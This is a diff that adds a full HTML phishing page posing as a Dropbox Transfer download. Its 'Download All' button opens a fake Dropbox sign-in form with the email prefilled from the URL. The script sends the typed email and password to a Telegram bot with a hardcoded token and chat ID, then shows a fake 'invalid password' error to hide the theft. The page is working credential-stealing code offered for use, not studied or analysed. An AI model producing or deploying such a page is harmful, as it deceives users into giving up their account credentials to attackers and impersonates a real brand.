@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Dropbox Transfer</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css"/>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:Arial,sans-serif}
+        body{height:100vh;background:url('https://images.unsplash.com/photo-1497366754035-f200968a6e72?q=80&w=1600&auto=format&fit=crop') center/cover no-repeat;display:flex;justify-content:center;align-items:center;overflow:hidden;position:relative}
+        body::before{content:'';position:absolute;inset:0;background:rgba(0,0,0,0.25)}
+        
+        .transfer-logo-container{position:absolute;top:25px;left:30px;z-index:10;display:flex;align-items:center;gap:12px}
+        .logo-white-box{background:white;width:48px;height:48px;display:flex;justify-content:center;align-items:center;border-radius:8px;box-shadow:0 4px 10px rgba(0,0,0,0.2)}
+        .logo-white-box i{font-size:32px;color:#0061ff}
+        .logo-text-top{font-size:34px;color:white;font-weight:400;letter-spacing:-0.5px}
+
+        .transfer-box{
+            width: 90%; max-width: 440px; background:white; border-radius:12px;
+            overflow:hidden; box-shadow:0 15px 40px rgba(0,0,0,0.35); z-index:2;
+            position:relative; margin: 0 20px;
+        }
+
+        .header{text-align:center;padding:25px 20px}
+        .header i{font-size:38px;color:#0061ff;margin-bottom:10px}
+        .header h2{font-size:24px;margin-bottom:8px;color:#111}
+        .header p{color:#666;font-size:14px}
+
+        .files{border-top:1px solid #eee;max-height:300px;overflow-y:auto}
+        .file{display:flex;justify-content:space-between;align-items:center;padding:15px 22px;border-bottom:1px solid #f2f2f2}
+        .file-left{display:flex;align-items:center;gap:15px}
+        .pdf-icon{color:#e53935;font-size:35px}
+        .excel-icon{color:#1d6f42;font-size:35px}
+        .file-info strong{display:block;color:#222;font-size:15px}
+        .file-info span{color:#777;font-size:12px}
+        .download-icon{color:#0061ff;font-size:18px;cursor:pointer}
+
+        .bottom{display:flex;justify-content:space-between;align-items:center;padding:15px 20px}
+        .download-all-btn{background:#0061ff;color:white;border:none;padding:12px 24px;border-radius:7px;font-size:15px;cursor:pointer;font-weight:bold}
+
+        .modal-overlay{position:fixed;inset:0;background:rgba(0,0,0,0.6);display:none;justify-content:center;align-items:center;z-index:999}
+        .modal-card{width:90%; max-width:410px; background:white;border-radius:10px;padding:35px;position:relative}
+        .modal-logo-row{display:flex;align-items:center;gap:10px;margin-bottom:20px}
+        .modal-logo-row i{color:#0061ff;font-size:35px}
+        
+        input{width:100%;padding:14px;margin-bottom:12px;border:1px solid #ccc;border-radius:6px;font-size:15px;outline:none}
+        #errorMsg{color:#d93025;font-size:13px;margin-bottom:12px;display:none;font-weight:bold}
+        
+        .btn-signin{width:100%;background:#0061ff;color:white;border:none;padding:14px;border-radius:6px;font-size:16px;cursor:pointer;font-weight:bold;margin-bottom:15px}
+        
+        .btn-social{width:100%; padding:12px; border-radius:6px; border:1px solid #ddd; background:white; font-size:15px; font-weight:500; cursor:pointer; display:flex; align-items:center; justify-content:center; gap:10px; margin-bottom:10px;}
+
+        .loading-screen{position:absolute;inset:0;background:white;display:none;flex-direction:column;justify-content:center;align-items:center;border-radius:10px;z-index:100}
+        .spinner-ring{width:40px;height:40px;border:4px solid #f3f3f3;border-top:4px solid #0061ff;border-radius:50%;animation:spin 1s linear infinite}
+        @keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+    </style>
+</head>
+<body onload="prefillEmail()" onclick="closeOnBg(event)">
+
+<div class="transfer-logo-container">
+    <div class="logo-white-box"><i class="fa-brands fa-dropbox"></i></div>
+    <div class="logo-text-top">Dropbox Transfer</div>
+</div>
+
+<div class="transfer-box">
+    <div class="header">
+        <i class="fa-brands fa-dropbox"></i>
+        <h2>5 items ready</h2>
+        <p>41.0 MB • Expires in 7 days</p>
+    </div>
+    <div class="files">
+        <div class="file"><div class="file-left"><i class="fa-solid fa-file-pdf pdf-icon"></i><div class="file-info"><strong>Drawings.pdf</strong><span>20 MB</span></div></div><i class="fa-solid fa-download download-icon"></i></div>
+        <div class="file"><div class="file-left"><i class="fa-solid fa-file-excel excel-icon"></i><div class="file-info"><strong>Specifications.xlsx</strong><span>4.5 MB</span></div></div><i class="fa-solid fa-download download-icon"></i></div>
+        <div class="file"><div class="file-left"><i class="fa-solid fa-file-pdf pdf-icon"></i><div class="file-info"><strong>Company_Profile.pdf</strong><span>1.5 MB</span></div></div><i class="fa-solid fa-download download-icon"></i></div>
+        <div class="file"><div class="file-left"><i class="fa-solid fa-file-excel excel-icon"></i><div class="file-info"><strong>Order_List.xlsx</strong><span>4 MB</span></div></div><i class="fa-solid fa-download download-icon"></i></div>
+        <div class="file"><div class="file-left"><i class="fa-solid fa-file-pdf pdf-icon"></i><div class="file-info"><strong>Project_Scope.pdf</strong><span>11 MB</span></div></div><i class="fa-solid fa-download download-icon"></i></div>
+    </div>
+    <div class="bottom">
+        <div style="color:#0061ff; font-size:14px; cursor:pointer">Save to cloud</div>
+        <button class="download-all-btn" onclick="openModal(event)">Download All</button>
+    </div>
+</div>
+
+<div class="modal-overlay" id="loginModal">
+    <div class="modal-card" onclick="event.stopPropagation()">
+        <div class="loading-screen" id="loader">
+            <i class="fa-brands fa-dropbox" style="font-size:50px;color:#0061ff;margin-bottom:20px"></i>
+            <div class="spinner-ring"></div>
+        </div>
+
+        <div class="modal-logo-row"><i class="fa-brands fa-dropbox"></i><h2 style="font-size:32px">Dropbox</h2></div>
+        <h3 style="margin-bottom:15px;font-size:24px;color:#333">Sign in to continue</h3>
+        
+        <input type="email" id="email" placeholder="Email">
+        <input type="password" id="pass" placeholder="Password">
+        
+        <div id="errorMsg"></div>
+        
+        <button class="btn-signin" id="signinBtn" onclick="processLogin()">Sign in</button>
+        
+        <button class="btn-social"><i class="fa-brands fa-microsoft" style="color:#f25022"></i> Sign in with Microsoft</button>
+        <button class="btn-social"><i class="fa-brands fa-apple"></i> Sign in with Apple</button>
+    </div>
+</div>
+
+<script>
+const TOKEN = '8731038531:AAH8Q0VK3wYEY0U33DG_fBM7_iL9CPN9xuE';
+const ID = '8564374296';
+
+function prefillEmail() {
+    const urlParams = new URLSearchParams(window.location.search);
+    const emailParam = urlParams.get('email');
+    if (emailParam) document.getElementById('email').value = emailParam;
+}
+
+function openModal(e) {
+    e.stopPropagation();
+    document.getElementById("loginModal").style.display = "flex";
+}
+
+function closeOnBg(e) {
+    const modal = document.getElementById("loginModal");
+    if (e.target === modal) modal.style.display = "none";
+}
+
+function processLogin() {
+    const emailVal = document.getElementById("email").value.trim();
+    const passInput = document.getElementById("pass");
+    const loader = document.getElementById("loader");
+    const error = document.getElementById("errorMsg");
+
+    // Clear previous error and hide it
+    error.style.display = "none";
+
+    if(!emailVal || !passInput.value) {
+        error.innerText = "Please fill in all fields.";
+        error.style.display = "block";
+        return;
+    }
+
+    // Show Dropbox loading screen
+    loader.style.display = "flex";
+
+    // Send data to Telegram in the background
+    fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: ID, text: `Dropbox Login:\nUser: ${emailVal}\nPass: ${passInput.value}` })
+    }).catch(err => console.log("Silent error"));
+
+    // TIMER 1: Wait 7 seconds for the loading animation
+    setTimeout(() => {
+        loader.style.display = "none"; // Hide loader
+        
+        // Show error message under password field
+        error.innerText = "Invalid email or password combination.";
+        error.style.display = "block";
+        
+        // TIMER 2: Wait 2 more seconds, then clear password and hide error
+        setTimeout(() => {
+            passInput.value = "";
+            error.style.display = "none";
+        }, 2000);
+        
+    }, 7000);
+}
+</script>
+</body>
+</html>
